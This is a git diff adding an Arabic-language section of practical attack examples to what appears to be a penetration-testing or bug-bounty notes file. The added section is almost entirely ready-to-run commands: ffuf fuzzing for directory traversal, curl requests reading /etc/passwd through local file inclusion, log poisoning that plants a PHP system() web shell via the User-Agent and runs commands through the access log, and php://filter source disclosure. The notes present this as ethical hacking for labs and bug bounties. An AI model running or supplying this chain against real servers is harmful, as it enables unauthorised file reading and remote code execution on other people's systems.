@@ -91,5 +91,26 @@
 
 > لو لقيت ثغرة حلوة → اكتبها هنا قبل ما تنساها  
 > لو عندك أداة جديدة صارت game-changer → أضفها
+## أمثلة عملية واقعية (Practical Real-World Examples)
 
+هنا سيناريوهات شائعة في 2025–2026 مع الخطوات اللي فعلياً بتنجح (أو بتنجح غالباً) في بيئات حقيقية/ labs / bug bounty. كل مثال مع أوامر جاهزة + تفسير سريع.
+
+### 1. اكتشاف واستغلال Directory Traversal → LFI → RCE (Web → Server)
+
+**سيناريو شائع 2026:** تطبيق PHP قديم أو misconfigured Nginx/Apache يسمح بقراءة ملفات خارج الـ web root.
+
+**خطوات عملية:**
+```bash
+# 1. فحص بسيط بـ ffuf (سريع وفعال)
+ffuf -u "https://target.com/index.php?file=../../FUZZ" -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -fc 404 -fs 0 -t 50
+
+# 2. إذا لقيت ../etc/passwd → جرب LFI
+curl "https://target.com/index.php?file=../../../etc/passwd"
+
+# 3. تصعيد → Log Poisoning (إذا كان log في مكان يمكن الوصول له)
+curl "https://target.com/" -A "<?php system(\$_GET['cmd']); ?>"
+curl "https://target.com/index.php?file=/var/log/apache2/access.log&cmd=id"
+
+# 4. أو php://filter لقراءة source
+curl "https://target.com/index.php?file=php://filter/convert.base64-encode/resource=index.php"
 استمتع بالهجوم الأخلاقي 🩸
